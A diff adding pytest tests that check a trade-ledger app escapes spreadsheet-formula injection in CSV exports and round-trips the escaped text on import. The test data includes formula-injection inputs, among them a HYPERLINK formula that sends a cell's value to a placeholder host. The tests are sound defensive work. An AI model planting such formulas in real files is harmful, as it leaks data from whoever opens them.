@@ -516,3 +516,49 @@ def test_g1_13_a_trade_gone_since_it_was_read_is_a_404(
     url = f"/api/trades/{tid}"
     r = c.delete(url) if verb == "delete" else c.put(url, json=body)
     assert (r.status_code, r.json()) == (404, {"error": "no such trade"})  # was: 500 KeyError
+
+
+# -- g1-10: an exported text cell does not start a spreadsheet formula ---------------------
+
+
+def test_g1_10_text_cells_are_escaped_and_read_back() -> None:
+    from fah.ledger import csvio
+
+    for raw in ("=1+1", "+1+1", "-2", "@SUM(A1)", "\tx", "'=1+1", "''@x"):
+        assert csvio.safe_text(raw) == "'" + raw
+        assert csvio.plain_text(csvio.safe_text(raw)) == raw
+    for raw in ("", "bought low", "a=b", "'quoted'", "5 - 3", "'"):
+        assert csvio.safe_text(raw) == raw and csvio.plain_text(raw) == raw
+
+
+@pytest.mark.db
+def test_g1_10_exported_text_cells_do_not_start_a_formula(pair: Two) -> None:
+    """bob writes a note; the admin exports bob's ledger (`?user=2`) and opens it in a
+    spreadsheet, which runs a cell that starts with = + - @ as a formula. The text cells
+    (note, source, item name) get a leading apostrophe; the number cells stay numbers,
+    and the file imports back to the same rows."""
+    import csv
+    import io
+
+    a, b, db = pair
+    note = '=HYPERLINK("https://example.invalid/?x="&A1,"see")'
+    assert b.post("/api/trades", json=_trade("buy", 5, 1, note=note)).status_code == 201
+    drop = _trade("adjust", -2, 0, ts="2026-12-10T14:00:00Z")
+    assert b.post("/api/trades", json=drop).status_code == 201
+    text = HEAD + "2026-12-10T13:00:00Z,111,1,buy,1,1,,,,+1+1,@SUM(A1)\n"
+    assert _imp(b, text).status_code == 200
+    db.execute(
+        "UPDATE item SET name = '-Item' WHERE item_id = (SELECT item_id FROM sku WHERE sku_id = 1)"
+    )
+    out = a.get("/api/trades/export?user=2").text
+    rows = list(csv.DictReader(io.StringIO(out)))
+    cells = [r[k] for r in rows for k in ("item_name", "note", "source")]
+    assert [c for c in cells if c[:1] in ("=", "+", "-", "@", "\t", "\r")] == []
+    assert [r["note"] for r in rows] == ["'" + note, "'+1+1", ""]
+    assert rows[1]["source"] == "'@SUM(A1)" and rows[0]["item_name"] == "'-Item"
+    assert rows[2]["qty"] == "-2"  # a number column is not text
+    # the admin imports bob's file into the own (empty) ledger: the same rows, the same text
+    assert _imp(a, out).status_code == 200
+    assert a.get("/api/trades/export").text == out
+    got = db.execute("SELECT note, source FROM trade WHERE user_id = 1 ORDER BY ts").fetchall()
+    assert got == [(note, "form"), ("+1+1", "@SUM(A1)"), ("", "form")]
